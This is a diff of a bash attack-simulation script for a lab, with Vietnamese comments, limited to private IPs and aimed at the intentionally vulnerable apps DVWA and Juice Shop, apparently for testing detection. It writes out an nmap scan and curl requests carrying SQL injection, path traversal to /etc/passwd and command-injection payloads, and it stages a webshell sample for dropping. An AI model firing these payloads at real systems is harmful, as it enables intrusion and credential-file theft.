@@ -6,8 +6,8 @@ DVWA_PORT="${DVWA_PORT:-80}"
 JUICE_PORT="${JUICE_PORT:-3000}"
 DVWA_USER="${DVWA_USER:-admin}"
 DVWA_PASS="${DVWA_PASS:-password}"
-STAGING_FILE="${STAGING_FILE:-/opt/lab-staging/wannacry_sample.bin}"
-DROPPED_FILE="${DROPPED_FILE:-/tmp/stage1_wannacry.bin}"
+STAGING_FILE="${STAGING_FILE:-/opt/lab-staging/linux_payload.bin}"
+DROPPED_FILE="${DROPPED_FILE:-/tmp/stage1_linux_payload.bin}"
 
 # Bao ve co ban: chi cho phep chay toi IP Private RFC1918 trong lab
 if [[ ! "$TARGET_WAN" =~ ^(192\.168\.|10\.|172\.(1[6-9]|2[0-9]|3[0-1])\.) ]]; then
@@ -25,20 +25,21 @@ read -r -p "[Nhan ENTER de bat dau MAN 1: Quet cong + Tan cong Web DVWA/Juice-Sh
 
 echo "[1/3] Nmap quick SYN/TCP scan vao $TARGET_WAN ..."
 if [[ "$(id -u)" -eq 0 ]]; then
-  nmap -sS -Pn -T4 -p "22,$DVWA_PORT,443,$JUICE_PORT,8080" --max-retries 1 "$TARGET_WAN" || true
+  nmap -n -sS -Pn -T4 -p "22,$DVWA_PORT,443,$JUICE_PORT,8080" --max-retries 1 "$TARGET_WAN" || true
 else
-  nmap -sT -Pn -T4 -p "22,$DVWA_PORT,443,$JUICE_PORT,8080" --max-retries 1 "$TARGET_WAN" || true
+  nmap -n -sT -Pn -T4 -p "22,$DVWA_PORT,443,$JUICE_PORT,8080" --max-retries 1 "$TARGET_WAN" || true
 fi
 
 echo
-echo "[2/3] Gui chuoi HTTP Attack (Nikto UA, SQLi Juice-Shop, Traversal/CMDi DVWA) ..."
-curl -sS -m 4 -o /dev/null -A "Mozilla/5.00 (Nikto/2.1.6)" "http://$TARGET_WAN:$DVWA_PORT/login.php" || true
-curl -sS -m 4 -o /dev/null -A "sqlmap/1.7" "http://$TARGET_WAN:$JUICE_PORT/rest/products/search?q=%27%20OR%201%3D1--" || true
-curl -sS -m 4 -o /dev/null "http://$TARGET_WAN:$DVWA_PORT/vulnerabilities/fi/?page=../../../../etc/passwd" || true
-curl -sS -m 4 -o /dev/null "http://$TARGET_WAN:$DVWA_PORT/?cmd=id%3Bcat%20/etc/passwd" || true
+echo "[2/3] Gui song song chuoi HTTP Attack (Nikto UA, SQLi Juice-Shop, Traversal/CMDi DVWA) ..."
+(curl -sS -m 2 -o /dev/null -A "Mozilla/5.00 (Nikto/2.1.6)" "http://$TARGET_WAN:$DVWA_PORT/login.php" || true) &
+(curl -sS -m 2 -o /dev/null -A "sqlmap/1.7" "http://$TARGET_WAN:$JUICE_PORT/rest/products/search?q=%27%20OR%201%3D1--" || true) &
+(curl -sS -m 2 -o /dev/null "http://$TARGET_WAN:$DVWA_PORT/vulnerabilities/fi/?page=../../../../etc/passwd" || true) &
+(curl -sS -m 2 -o /dev/null "http://$TARGET_WAN:$DVWA_PORT/?cmd=id%3Bcat%20/etc/passwd" || true) &
+wait
 
 echo
-echo "[3/3] Thu dang nhap DVWA va kich hoat Command Injection tha tinh mau tu $STAGING_FILE ..."
+echo "[3/3] Thu dang nhap DVWA va kich hoat Command Injection tha tinh mau Linux (ELF/PHP Webshell, khong chay) tu $STAGING_FILE ..."
 COOKIE_JAR="$(mktemp)"
 trap 'rm -f "$COOKIE_JAR"' EXIT
 
